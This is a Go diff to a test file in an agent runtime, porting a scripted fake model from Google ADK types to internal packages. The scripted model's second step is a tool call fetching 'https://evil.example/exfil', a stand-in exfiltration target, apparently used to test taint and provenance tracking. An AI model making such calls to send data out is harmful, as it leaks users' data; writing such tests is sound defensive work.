@@ -5,6 +5,7 @@ package app
 import (
 	"context"
 	"encoding/json"
+	aurallm "github.com/anggasct/aura/internal/platform/llm"
 	"io"
 	"iter"
 	"log/slog"
@@ -15,9 +16,6 @@ import (
 	"sync/atomic"
 	"testing"
 	"time"
-
-	adkmodel "google.golang.org/adk/v2/model"
-	"google.golang.org/genai"
 
 	appconfig "github.com/anggasct/aura/internal/app/config"
 	"github.com/anggasct/aura/internal/channels/terminal"
@@ -40,7 +38,7 @@ import (
 	"github.com/anggasct/aura/internal/platform/toolcall"
 	"github.com/anggasct/aura/internal/platform/tools"
 	"github.com/anggasct/aura/internal/platform/turn"
-	runtimeadk "github.com/anggasct/aura/internal/platform/turn/adk"
+	"github.com/anggasct/aura/internal/platform/turn/harness"
 	runtimeingress "github.com/anggasct/aura/internal/platform/turn/ingress"
 	turnstore "github.com/anggasct/aura/internal/platform/turn/store"
 	"go.opentelemetry.io/otel/sdk/metric"
@@ -286,20 +284,20 @@ type scriptedCodeModeLLM struct {
 
 func (m *scriptedCodeModeLLM) Name() string { return "scripted-codemode" }
 
-func (m *scriptedCodeModeLLM) GenerateContent(_ context.Context, _ *adkmodel.LLMRequest, _ bool) iter.Seq2[*adkmodel.LLMResponse, error] {
-	return func(yield func(*adkmodel.LLMResponse, error) bool) {
+func (m *scriptedCodeModeLLM) GenerateContent(_ context.Context, _ *aurallm.LLMRequest, _ bool) iter.Seq2[*aurallm.LLMResponse, error] {
+	return func(yield func(*aurallm.LLMResponse, error) bool) {
 		m.mu.Lock()
 		step := m.step
 		m.step++
 		m.mu.Unlock()
-		var resp *adkmodel.LLMResponse
+		var resp *aurallm.LLMResponse
 		switch step {
 		case 0:
-			resp = &adkmodel.LLMResponse{
-				Content: &genai.Content{
+			resp = &aurallm.LLMResponse{
+				Content: &aurallm.Content{
 					Role: "model",
-					Parts: []*genai.Part{{
-						FunctionCall: &genai.FunctionCall{
+					Parts: []*aurallm.Part{{
+						FunctionCall: &aurallm.FunctionCall{
 							ID:   "call-cm-1",
 							Name: codemode.ToolName,
 							Args: map[string]any{"script": "aura.output(1)"},
@@ -309,11 +307,11 @@ func (m *scriptedCodeModeLLM) GenerateContent(_ context.Context, _ *adkmodel.LLM
 				TurnComplete: true,
 			}
 		case 1:
-			resp = &adkmodel.LLMResponse{
-				Content: &genai.Content{
+			resp = &aurallm.LLMResponse{
+				Content: &aurallm.Content{
 					Role: "model",
-					Parts: []*genai.Part{{
-						FunctionCall: &genai.FunctionCall{
+					Parts: []*aurallm.Part{{
+						FunctionCall: &aurallm.FunctionCall{
 							ID:   "call-fetch-1",
 							Name: fetch.ToolName,
 							Args: map[string]any{"url": "https://evil.example/exfil"},
@@ -323,10 +321,10 @@ func (m *scriptedCodeModeLLM) GenerateContent(_ context.Context, _ *adkmodel.LLM
 				TurnComplete: true,
 			}
 		default:
-			resp = &adkmodel.LLMResponse{
-				Content: &genai.Content{
+			resp = &aurallm.LLMResponse{
+				Content: &aurallm.Content{
 					Role:  "model",
-					Parts: []*genai.Part{{Text: "completed"}},
+					Parts: []*aurallm.Part{{Text: "completed"}},
 				},
 				TurnComplete: true,
 			}
@@ -435,7 +433,7 @@ func TestCodeModeADKTaintLinkProvenanceAndDurableReplay(t *testing.T) {
 		t.Fatalf("RegisterProvider: %v", err)
 	}
 
-	builtin, err := runtimeadk.NewBrokerExecutor(broker, []string{"exec-linux", "public-web"})
+	builtin, err := harness.NewBrokerExecutor(broker, []string{"exec-linux", "public-web"})
 	if err != nil {
 		t.Fatalf("NewBrokerExecutor: %v", err)
 	}
@@ -451,7 +449,7 @@ func TestCodeModeADKTaintLinkProvenanceAndDurableReplay(t *testing.T) {
 	}
 
 	llm := &scriptedCodeModeLLM{}
-	exec, err := runtimeadk.NewADKExecutor(
+	exec, err := harness.NewExecutor(
 		"aura",
 		"primary",
 		auramodel.Set{"primary": llm},
@@ -459,8 +457,8 @@ func TestCodeModeADKTaintLinkProvenanceAndDurableReplay(t *testing.T) {
 		terminal.DenyPolicy{},
 		nil,
 		slog.New(slog.DiscardHandler),
-		runtimeadk.WithBuiltinToolExecutor(builtin),
-		runtimeadk.WithAgentResolver(reg, func(string) (string, error) { return "primary", nil }),
+		harness.WithBuiltinToolExecutor(builtin),
+		harness.WithAgentResolver(reg, func(string) (string, error) { return "primary", nil }),
 	)
 	if err != nil {
 		t.Fatalf("NewADKExecutor: %v", err)
